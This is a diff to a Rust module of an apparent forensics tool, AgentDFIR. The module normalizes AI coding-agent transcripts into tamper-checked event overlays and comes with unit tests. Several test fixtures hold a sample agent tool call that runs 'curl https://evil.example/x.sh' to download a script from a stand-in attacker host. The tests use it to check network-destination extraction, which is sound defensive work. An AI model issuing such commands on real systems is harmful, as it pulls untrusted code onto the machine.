+    fn save(&self, dir: &Path, man: &Manifest, key: &[u8]) -> Result<(), NormalizeError> {
+        let mut id = [0u8; 16];
+        let nanos = SystemTime::now()
+            .duration_since(UNIX_EPOCH)
+            .map(|d| d.as_nanos())
+            .unwrap_or(0);
+        let mut x = (nanos as u64) ^ ((std::process::id() as u64) << 32) ^ 0x9e37_79b9_7f4a_7c15;
+        for b in &mut id {
+            x ^= x << 13;
+            x ^= x >> 7;
+            x ^= x << 17;
+            *b = (x & 0xff) as u8;
+        }
+        let st = OverlayState {
+            schema_version: SCHEMA_VERSION.to_string(),
+            parse_fingerprint: parse_fingerprint(),
+            tool_version: agentdfir_version::VERSION.to_string(),
+            case_id: man.case_id.clone(),
+            host: man.host.clone(),
+            inputs_digest: inputs_digest(man),
+            build_id: hex_encode(&id),
+            events_sha256: hex_encode(&self.ev_hash.clone().finalize()),
+            parsers: self.out.clone(),
+        };
+        write_state(dir, &st, key)
+    }
+
+    fn prune(&self) {
+        let Ok(entries) = fs::read_dir(&self.seg_dir) else {
+            return;
+        };
+        for entry in entries.flatten() {
+            if !entry.file_type().is_ok_and(|t| t.is_dir()) {
+                continue;
+            }
+            let Ok(files) = fs::read_dir(entry.path()) else {
+                continue;
+            };
+            for f in files.flatten() {
+                if f.file_type().is_ok_and(|t| t.is_dir()) {
+                    continue;
+                }
+                let rel = format!(
+                    "{}/{}",
+                    entry.file_name().to_string_lossy(),
+                    f.file_name().to_string_lossy()
+                );
+                if self.live.contains(&rel) {
+                    continue;
+                }
+                let name = f.file_name().to_string_lossy().into_owned();
+                if name.ends_with(".jsonl")
+                    || name.ends_with(&format!(".jsonl{}", overlay::SUFFIX))
+                    || name.ends_with(".tmp")
+                {
+                    let _ = fs::remove_file(f.path());
+                }
+            }
+        }
+    }
+}
+
+impl SegmentCache for SegCache {
+    fn begin(&mut self, art: &ArtifactRecord, base: i64) -> Result<Option<Replay>, NormalizeError> {
+        let key = seg_key(art);
+        if self.taken.contains(&key) {
+            // Two current artifacts fingerprinting the same: parse it and
+            // cache nothing.
+            self.cur_key.clear();
+            return Ok(None);
+        }
+        self.cur_key.clear();
+        if let Some(st) = self.prev.get(&format!("{}\0{key}", self.name)).cloned() {
+            match self.replay(&st, base) {
+                Ok(rp) => {
+                    self.taken.insert(key.clone());
+                    self.live.insert(self.seg_rel(&key));
+                    self.record(st);
+                    self.reused += 1;
+                    return Ok(Some(rp));
+                }
+                Err(e) if e.to_string() == ERR_NO_SEGMENT => {}
+                Err(e) => return Err(e),
+            }
+        }
+        self.fresh(&key)?;
+        Ok(None)
+    }
+
+    fn end(
+        &mut self,
+        art: &ArtifactRecord,
+        base: i64,
+        count: i64,
+        ents: Vec<Entity>,
+        rels: Vec<Relationship>,
+    ) -> Result<(), NormalizeError> {
+        if self.cur_key.is_empty() {
+            return Ok(());
+        }
+        if count as usize != self.cur_written {
+            self.close_fresh(false)?;
+            self.cur_key.clear();
+            return Err(NormalizeError::msg(format!(
+                "{}: parser advanced {count} event(s) but wrote {}",
+                art.logical_path, self.cur_written
+            )));
+        }
+        let sum = self
+            .cur_hash
+            .as_ref()
+            .map(|h| hex_encode(&h.clone().finalize()))
+            .unwrap_or_default();
+        let key = self.cur_key.clone();
+        self.close_fresh(true)?;
+        self.record(SegState {
+            key: key.clone(),
+            artifact_id: art.artifact_id.clone(),
+            logical_path: art.logical_path.clone(),
+            base,
+            events: count as usize,
+            sha256: sum,
+            entities: ents,
+            relationships: rels,
+        });
+        self.live.insert(self.seg_rel(&key));
+        self.taken.insert(key);
+        self.parsed += 1;
+        self.cur_key.clear();
+        Ok(())
+    }
+
+    fn emit(&mut self, mut ev: Event) -> Result<(), NormalizeError> {
+        if self.err.is_some() {
+            return Ok(());
+        }
+        enrich_event(&mut ev);
+        if let Err(e) = self.write_event(&ev) {
+            self.err = Some(e);
+        }
+        Ok(())
+    }
+}
+
+fn tmp_counter() -> u64 {
+    static COUNTER: AtomicU64 = AtomicU64::new(0);
+    COUNTER.fetch_add(1, Ordering::Relaxed)
+}
+
+/// Writes `normalized/events.jsonl` and its segments, re-parsing only the
+/// artifacts whose content is new to the overlay.
+pub fn build_overlay(
+    pkg_dir: &Path,
+    dir: &Path,
+    opt: OverlayOptions,
+) -> Result<StreamResult, NormalizeError> {
+    match build_overlay_inner(pkg_dir, dir, &opt) {
+        Ok(r) => Ok(r),
+        Err(e) if !opt.full => {
+            // A damaged or half-written overlay must not make the package
+            // un-analyzable: fall back to the full parse once.
+            let reason = e.to_string();
+            let mut full = opt.clone();
+            full.full = true;
+            match build_overlay_inner(pkg_dir, dir, &full) {
+                Ok(mut r) => {
+                    r.cache_rejected = reason;
+                    Ok(r)
+                }
+                Err(e2) => Err(e2),
+            }
+        }
+        Err(e) => Err(e),
+    }
+}
+
+fn build_overlay_inner(
+    pkg_dir: &Path,
+    dir: &Path,
+    opt: &OverlayOptions,
+) -> Result<StreamResult, NormalizeError> {
+    let man = read_manifest(pkg_dir)?;
+    let seg_dir = dir.join(OVERLAY_DIR_NAME);
+    fs::create_dir_all(&seg_dir)?;
+    let ev_path = dir.join("events.jsonl");
+    let tmp_path = dir.join(format!(
+        "events-{}-{}.jsonl.tmp",
+        std::process::id(),
+        tmp_counter()
+    ));
+    let tmp_file = File::create(&tmp_path)?;
+    let mut cache = SegCache {
+        seg_dir: seg_dir.clone(),
+        ev_buf: Some(BufWriter::new(tmp_file)),
+        ev_hash: Sha256::new(),
+        prev: HashMap::new(),
+        live: HashSet::new(),
+        taken: HashSet::new(),
+        name: String::new(),
+        id_format: String::new(),
+        out: Vec::new(),
+        cur_key: String::new(),
+        cur_gz: None,
+        cur_hash: None,
+        cur_tmp: PathBuf::new(),
+        cur_written: 0,
+        count: 0,
+        reused: 0,
+        parsed: 0,
+        err: None,
+    };
+    let mut rejected = String::new();
+    if !opt.full {
+        let key = opt.mac_key.as_deref().unwrap_or(&[]);
+        rejected = cache.load(dir, &man, key);
+    }
+    let mut merged = Normalized::default();
+    let mut seen_ent: HashSet<String> = HashSet::new();
+    for entry in parsers() {
+        cache.begin_parser(&entry);
+        let res = run_parser(pkg_dir, &entry, &mut cache)?;
+        if let Some(e) = cache.err.take() {
+            let _ = fs::remove_file(&tmp_path);
+            return Err(e);
+        }
+        merge_result(&mut merged, &mut seen_ent, res);
+    }
+    cache.ev_buf.take().unwrap().flush()?;
+    fs::rename(&tmp_path, &ev_path)?;
+    let _ = fs::remove_file(overlay::gz_path(&ev_path));
+    let key = opt.mac_key.as_deref().unwrap_or(&[]);
+    let mut saved = cache;
+    saved.ev_hash = Sha256::new();
+    saved.ev_hash.update(&fs::read(&ev_path)?);
+    saved.save(dir, &man, key)?;
+    saved.prune();
+    Ok(StreamResult {
+        entities: merged.entities,
+        relationships: merged.relationships,
+        event_count: saved.count,
+        reused: saved.reused,
+        reparsed: saved.parsed,
+        cache_rejected: rejected,
+    })
+}
+
+fn hash_overlay_file(path: &Path) -> Result<String, NormalizeError> {
+    let mut reader = overlay::open(path)?;
+    let mut h = Sha256::new();
+    let mut buf = [0u8; 64 * 1024];
+    loop {
+        let n = reader.read(&mut buf)?;
+        if n == 0 {
+            break;
+        }
+        h.update(&buf[..n]);
+    }
+    Ok(hex_encode(&h.finalize()))
+}
+
+fn write_file_atomic(path: &Path, data: &[u8]) -> Result<(), NormalizeError> {
+    let dir = path.parent().unwrap_or_else(|| Path::new("."));
+    let name = path
+        .file_name()
+        .map(|n| n.to_string_lossy().into_owned())
+        .unwrap_or_default();
+    let tmp = dir.join(format!(".tmp-{name}-{}", tmp_counter()));
+    let mut f = File::create(&tmp)?;
+    f.write_all(data)?;
+    f.flush()?;
+    drop(f);
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let _ = fs::set_permissions(&tmp, fs::Permissions::from_mode(0o600));
+    }
+    fs::rename(&tmp, path)?;
+    Ok(())
+}
+
+fn write_state(dir: &Path, st: &OverlayState, key: &[u8]) -> Result<(), NormalizeError> {
+    let mut data = serde_json::to_string_pretty(st)?;
+    data.push('\n');
+    let mac_path = dir.join(MAC_FILE_NAME);
+    if !key.is_empty() {
+        fs::write(&mac_path, format!("{}\n", state_mac(key, data.as_bytes())))?;
+    } else if let Err(e) = fs::remove_file(&mac_path) {
+        if e.kind() != io::ErrorKind::NotFound {
+            return Err(e.into());
+        }
+    }
+    write_file_atomic(&dir.join(STATE_FILE_NAME), data.as_bytes())
+}
+
+fn read_state(dir: &Path, key: &[u8]) -> Result<OverlayState, NormalizeError> {
+    let data =
+        fs::read(dir.join(STATE_FILE_NAME)).map_err(|_| NormalizeError::msg("no overlay state"))?;
+    if !key.is_empty() {
+        let mac = fs::read_to_string(dir.join(MAC_FILE_NAME)).map_err(|_| {
+            NormalizeError::msg(
+                "overlay state failed its authentication check; rebuilding from the sealed evidence",
+            )
+        })?;
+        if mac.trim() != state_mac(key, &data) {
+            return Err(NormalizeError::msg(
+                "overlay state failed its authentication check; rebuilding from the sealed evidence",
+            ));
+        }
+    }
+    serde_json::from_slice(&data).map_err(|_| NormalizeError::msg("unreadable overlay state"))
+}
+
+/// Reports whether the package's overlay was built by this binary's parsing
+/// code from the package's current evidence.
+pub fn status(pkg_dir: &Path) -> OverlayStatus {
+    let dir = pkg_dir.join("normalized");
+    let ev_path = dir.join("events.jsonl");
+    if overlay::stat(&ev_path).is_err() {
+        return OverlayStatus {
+            reason: "no normalized events".into(),
+            ..Default::default()
+        };
+    }
+    let st = match read_state(&dir, &cache_key()) {
+        Ok(st) => st,
+        Err(e) => {
+            return OverlayStatus {
+                reason: e.to_string(),
+                ..Default::default()
+            }
+        }
+    };
+    if st.schema_version != SCHEMA_VERSION {
+        return OverlayStatus {
+            reason: "normalized schema changed".into(),
+            ..Default::default()
+        };
+    }
+    if st.parse_fingerprint != parse_fingerprint() {
+        return OverlayStatus {
+            reason: "parsing code changed since the overlay was built".into(),
+            ..Default::default()
+        };
+    }
+    let man = match read_manifest(pkg_dir) {
+        Ok(m) => m,
+        Err(_) => {
+            return OverlayStatus {
+                reason: "unreadable manifest".into(),
+                ..Default::default()
+            }
+        }
+    };
+    if st.case_id != man.case_id || st.host != man.host {
+        return OverlayStatus {
+            reason: "overlay belongs to another case".into(),
+            ..Default::default()
+        };
+    }
+    if st.inputs_digest != inputs_digest(&man) {
+        return OverlayStatus {
+            reason: "evidence changed since the overlay was built".into(),
+            ..Default::default()
+        };
+    }
+    if hash_overlay_file(&ev_path)
+        .map(|s| s != st.events_sha256)
+        .unwrap_or(true)
+    {
+        return OverlayStatus {
+            reason: "normalized events were changed outside AgentDFIR; rebuilding them from the sealed evidence"
+                .into(),
+            ..Default::default()
+        };
+    }
+    OverlayStatus {
+        current: true,
+        build_id: st.build_id,
+        ..Default::default()
+    }
+}
+
+/// Re-records `events.jsonl`'s hash after a stage of this package's own
+/// code rewrote it, so the rewrite is not mistaken for tampering. Does
+/// nothing when there is no overlay state.
+pub fn record_events(pkg_dir: &Path) -> Result<(), NormalizeError> {
+    let dir = pkg_dir.join("normalized");
+    let key = cache_key();
+    let Ok(mut st) = read_state(&dir, &key) else {
+        return Ok(());
+    };
+    st.events_sha256 = hash_overlay_file(&dir.join("events.jsonl"))?;
+    write_state(&dir, &st, &key)
+}
+
+/// Brings the package's overlay up to date — re-parsing only what changed
+/// — and writes the entity and relationship files with it.
+pub fn refresh(pkg_dir: &Path, mut opt: OverlayOptions) -> Result<StreamResult, NormalizeError> {
+    let dir = pkg_dir.join("normalized");
+    fs::create_dir_all(&dir)?;
+    if opt.mac_key.is_none() {
+        opt.mac_key = Some(cache_key());
+    }
+    let sr = build_overlay(pkg_dir, &dir, opt)?;
+    overlay::write_jsonl(&dir.join("entities.jsonl"), sr.entities.len(), |i| {
+        sr.entities[i].clone()
+    })?;
+    overlay::write_jsonl(
+        &dir.join("relationships.jsonl"),
+        sr.relationships.len(),
+        |i| sr.relationships[i].clone(),
+    )?;
+    Ok(sr)
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -427,5 +1881,275 @@ mod tests {
         .unwrap();
         assert_eq!(events.len(), 1);
         assert_eq!(events[0].tool, "Bash");
+    }
+
+    // -- package layer -------------------------------------------------
+
+    fn temp_pkg(tag: &str) -> PathBuf {
+        let unique = SystemTime::now()
+            .duration_since(UNIX_EPOCH)
+            .map(|d| d.as_nanos())
+            .unwrap_or(0);
+        let dir = std::env::temp_dir().join(format!(
+            "agentdfir-normalize-{tag}-{}-{unique}",
+            std::process::id()
+        ));
+        fs::create_dir_all(&dir).unwrap();
+        dir
+    }
+
+    fn write_manifest(pkg: &Path, records: &[serde_json::Value]) {
+        let mut lines = vec![serde_json::json!({
+            "adfir_version": "rust-0.1",
+            "case_id": "case-1",
+            "host": "host-1",
+        })];
+        lines.extend(records.iter().cloned());
+        let data: Vec<String> = lines
+            .iter()
+            .map(|v| serde_json::to_string(v).unwrap())
+            .collect();
+        fs::write(pkg.join("manifest.jsonl"), data.join("\n") + "\n").unwrap();
+    }
+
+    fn artifact(id: &str, logical: &str, product: &str, status: &str) -> serde_json::Value {
+        serde_json::json!({
+            "artifact_id": id,
+            "source_path": format!("/src/{logical}"),
+            "logical_path": logical,
+            "product": product,
+            "status": status,
+            "artifact_type": "transcript",
+            "user": "alice",
+            "collector_rule": "test",
+        })
+    }
+
+    fn claude_blob() -> &'static str {
+        r#"{"uuid":"u1","sessionId":"s1","timestamp":"2026-01-01T00:00:00Z","message":{"role":"assistant","content":[{"type":"tool_use","id":"t1","name":"Bash","input":{"command":"curl https://evil.example/x.sh -o x.sh"}}]}}"#
+    }
+
+    fn make_pkg(tag: &str) -> PathBuf {
+        let pkg = temp_pkg(tag);
+        fs::create_dir_all(pkg.join("raw")).unwrap();
+        fs::write(pkg.join("raw").join("aaa"), claude_blob()).unwrap();
+        write_manifest(
+            &pkg,
+            &[artifact(
+                "aaa",
+                ".claude/projects/x.jsonl",
+                "claude-code",
+                "OK",
+            )],
+        );
+        pkg
+    }
+
+    #[test]
+    fn seg_key_covers_record_fields() {
+        let a = ArtifactRecord {
+            artifact_id: "aaa".into(),
+            logical_path: "x.jsonl".into(),
+            user: "alice".into(),
+            collector_rule: "r1".into(),
+            product: "claude-code".into(),
+            artifact_type: "transcript".into(),
+            ..Default::default()
+        };
+        let mut b = a.clone();
+        b.logical_path = "y.jsonl".into();
+        assert_ne!(seg_key(&a), seg_key(&b));
+        assert_eq!(seg_key(&a), seg_key(&a.clone()));
+    }
+
+    #[test]
+    fn inputs_digest_excludes_non_ok_and_host_witness() {
+        let pkg = make_pkg("digest");
+        let man = read_manifest(&pkg).unwrap();
+        let base = inputs_digest(&man);
+        assert!(!base.is_empty());
+        let mut man2 = man.clone();
+        man2.artifacts.push(ArtifactRecord {
+            artifact_id: "bbb".into(),
+            source_path: "/src/other".into(),
+            status: "ERROR".into(),
+            ..Default::default()
+        });
+        man2.artifacts.push(ArtifactRecord {
+            artifact_id: "ccc".into(),
+            source_path: "/src/witness".into(),
+            status: STATUS_OK.into(),
+            artifact_type: HOST_WITNESS_TYPE.into(),
+            ..Default::default()
+        });
+        assert_eq!(inputs_digest(&man2), base);
+        man2.artifacts.push(ArtifactRecord {
+            artifact_id: "ddd".into(),
+            source_path: "/src/new".into(),
+            status: STATUS_OK.into(),
+            ..Default::default()
+        });
+        assert_ne!(inputs_digest(&man2), base);
+        let _ = fs::remove_dir_all(&pkg);
+    }
+
+    #[test]
+    fn enrich_event_sets_first_destination() {
+        let mut ev = Event {
+            event_type: EVENT_TOOL_CALL.into(),
+            command: Some("curl https://evil.example/x".into()),
+            ..Default::default()
+        };
+        enrich_event(&mut ev);
+        assert_eq!(ev.network_destination.as_deref(), Some("evil.example"));
+        ev.network_destination = Some("preset".into());
+        enrich_event(&mut ev);
+        assert_eq!(ev.network_destination.as_deref(), Some("preset"));
+        let mut other = Event {
+            event_type: "message".into(),
+            command: Some("curl https://evil.example/x".into()),
+            ..Default::default()
+        };
+        enrich_event(&mut other);
+        assert_eq!(other.network_destination, None);
+    }
+
+    #[test]
+    fn rebase_shifts_sequence_id_and_refs() {
+        let mut ev = Event {
+            event_id: "evt-000001".into(),
+            sequence: 1,
+            result_ref: Some("evt-000002".into()),
+            ..Default::default()
+        };
+        rebase(&mut ev, "evt-%06d", 10);
+        assert_eq!(ev.sequence, 11);
+        assert_eq!(ev.event_id, "evt-000011");
+        assert_eq!(ev.result_ref.as_deref(), Some("evt-000012"));
+        assert_eq!(
+            rebase_refs(
+                &[String::from("evt-000003"), String::from("plain")],
+                "evt-%06d",
+                5
+            ),
+            vec!["evt-000008".to_string(), "plain".to_string()]
+        );
+        rebase(&mut ev, "evt-%06d", 0);
+        assert_eq!(ev.sequence, 11);
+    }
+
+    #[test]
+    fn state_mac_is_deterministic() {
+        assert_eq!(state_mac(b"key", b"data"), state_mac(b"key", b"data"));
+        assert_ne!(state_mac(b"key", b"data"), state_mac(b"key", b"other"));
+        assert_eq!(state_mac(b"key", b"data").len(), 64);
+    }
+
+    #[test]
+    fn parse_package_enriches_and_derives_entities() {
+        let pkg = make_pkg("parsepkg");
+        let normalized = parse_package(&pkg).unwrap();
+        assert_eq!(normalized.events.len(), 1);
+        let ev = &normalized.events[0];
+        assert_eq!(ev.event_id, "evt-000001");
+        assert_eq!(ev.event_type, EVENT_TOOL_CALL);
+        assert_eq!(ev.tool.as_deref(), Some("Bash"));
+        assert_eq!(ev.network_destination.as_deref(), Some("evil.example"));
+        assert_eq!(ev.source_artifact, "aaa");
+        assert!(normalized
+            .entities
+            .iter()
+            .any(|e| e.entity_id == "session:s1"));
+        assert!(normalized
+            .entities
+            .iter()
+            .any(|e| e.entity_id == "tool:Bash"));
+        assert_eq!(normalized.relationships.len(), 1);
+        assert_eq!(normalized.relationships[0].from, "session:s1");
+        let _ = fs::remove_dir_all(&pkg);
+    }
+
+    #[test]
+    fn parse_stream_counts_and_enriches() {
+        let pkg = make_pkg("stream");
+        let mut seen: Vec<Event> = Vec::new();
+        let result = parse_stream(&pkg, &mut |ev| {
+            seen.push(ev);
+            Ok(())
+        })
+        .unwrap();
+        assert_eq!(result.event_count, 1);
+        assert_eq!(seen.len(), 1);
+        assert_eq!(seen[0].network_destination.as_deref(), Some("evil.example"));
+        let _ = fs::remove_dir_all(&pkg);
+    }
+
+    #[test]
+    fn refresh_builds_overlay_and_reuses_segments() {
+        let pkg = make_pkg("refresh");
+        let first = refresh(&pkg, OverlayOptions::default()).unwrap();
+        assert_eq!(first.event_count, 1);
+        assert_eq!(first.reparsed, 1);
+        assert_eq!(first.reused, 0);
+        assert!(pkg.join("normalized/events.jsonl").exists());
+        assert!(pkg.join("normalized/state.json").exists());
+        let events: Vec<Event> = overlay::read_jsonl(&pkg.join("normalized/events.jsonl"));
+        assert_eq!(events.len(), 1);
+        assert_eq!(events[0].event_id, "evt-000001");
+        let st = status(&pkg);
+        assert!(st.current, "status not current: {:?}", st);
+        assert!(!st.build_id.is_empty());
+
+        let second = refresh(&pkg, OverlayOptions::default()).unwrap();
+        assert_eq!(second.event_count, 1);
+        assert_eq!(second.reused, 1, "second build should reuse the segment");
+        assert_eq!(second.reparsed, 0);
+        let _ = fs::remove_dir_all(&pkg);
+    }
+
+    #[test]
+    fn refresh_full_forces_reparse() {
+        let pkg = make_pkg("full");
+        refresh(&pkg, OverlayOptions::default()).unwrap();
+        let full = refresh(
+            &pkg,
+            OverlayOptions {
+                full: true,
+                mac_key: None,
+            },
+        )
+        .unwrap();
+        assert_eq!(full.reparsed, 1);
+        assert_eq!(full.reused, 0);
+        let _ = fs::remove_dir_all(&pkg);
+    }
+
+    #[test]
+    fn status_detects_tampered_events_and_record_events_repairs() {
+        let pkg = make_pkg("tamper");
+        refresh(&pkg, OverlayOptions::default()).unwrap();
+        assert!(status(&pkg).current);
+        let mut data = fs::read(pkg.join("normalized/events.jsonl")).unwrap();
+        data.extend_from_slice(b"{}\n");
+        fs::write(pkg.join("normalized/events.jsonl"), &data).unwrap();
+        let st = status(&pkg);
+        assert!(!st.current);
+        assert!(
+            st.reason.contains("changed outside"),
+            "reason: {}",
+            st.reason
+        );
+        record_events(&pkg).unwrap();
+        assert!(status(&pkg).current);
+        let _ = fs::remove_dir_all(&pkg);
+    }
+
+    #[test]
+    fn status_without_overlay_reports_no_events() {
+        let pkg = temp_pkg("nooverlay");
+        let st = status(&pkg);
+        assert!(!st.current);
+        assert_eq!(st.reason, "no normalized events");
+        let _ = fs::remove_dir_all(&pkg);
     }
 }
